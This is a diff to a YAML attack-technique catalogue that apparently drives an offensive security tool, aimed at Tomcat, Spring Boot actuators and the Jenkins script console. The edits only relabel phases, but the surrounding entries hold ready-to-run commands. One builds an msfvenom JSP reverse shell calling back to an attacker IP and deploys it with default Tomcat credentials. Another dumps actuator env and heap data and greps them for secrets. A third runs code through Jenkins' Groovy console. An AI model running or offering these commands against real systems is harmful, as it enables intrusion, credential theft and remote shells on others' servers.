@@ -1,5 +1,6 @@
 id: cms-frameworks
 title: CMS, Frameworks & Enterprise Apps (WordPress, Tomcat, Jenkins, Spring)
+kind: service
 category: web
 description: Targeted attack vectors for common CMS platforms (WordPress, Joomla, Drupal), Java application servers (Tomcat, WebLogic), CI/CD pipelines (Jenkins), and modern frameworks (Spring Boot, Laravel).
 triggers:
@@ -34,7 +35,7 @@ techniques:
       - https://github.com/wpscanteam/wpscan
   - id: cms-tomcat-war-upload
     title: Apache Tomcat Manager WAR Reverse Shell Deployment
-    phase: exploitation
+    phase: foothold
     purpose: Authenticate to Tomcat Web Application Manager (`/manager/html`) with default credentials and deploy a malicious `.war` package containing a Java JSP reverse shell.
     commands:
       - cmd: msfvenom -p java/jsp_shell_reverse_tcp LHOST={{ATTACKER_IP}} LPORT=4444 -f war -o shell.war && curl -u '{{USERNAME|tomcat}}:{{PASSWORD|s3cret}}' -T shell.war "http://{{TARGET}}:{{PORT|8080}}/manager/text/deploy?path=/shell&update=true"
@@ -46,7 +47,7 @@ techniques:
       - https://book.hacktricks.xyz/network-services-pentesting/pentesting-web/tomcat
   - id: cms-spring-boot-actuators
     title: Spring Boot Actuator HeapDump & Env Exploitation
-    phase: exploitation
+    phase: foothold
     purpose: Query exposed Spring Boot Actuator endpoints (`/actuator/heapdump`, `/actuator/env`, `/actuator/gateway`) to extract plaintext passwords or execute code via H2 RCE.
     commands:
       - cmd: curl -s http://{{TARGET}}:{{PORT|8080}}/actuator/env; curl -s -O http://{{TARGET}}:{{PORT|8080}}/actuator/heapdump; strings heapdump | grep -iE 'password|secret|key' | head -n 40
@@ -59,7 +60,7 @@ techniques:
       - https://book.hacktricks.xyz/network-services-pentesting/pentesting-web/spring-actuators
   - id: cms-jenkins-script-console-rce
     title: Jenkins Groovy Script Console Remote Code Execution
-    phase: exploitation
+    phase: foothold
     purpose: Execute arbitrary Groovy code as SYSTEM / root via the administrative Jenkins Script Console (`/script`).
     commands:
       - cmd: curl -s -X POST -u '{{USERNAME|admin}}:{{PASSWORD|admin}}' -d 'script=println+"whoami".execute().text' http://{{TARGET}}:{{PORT|8080}}/script
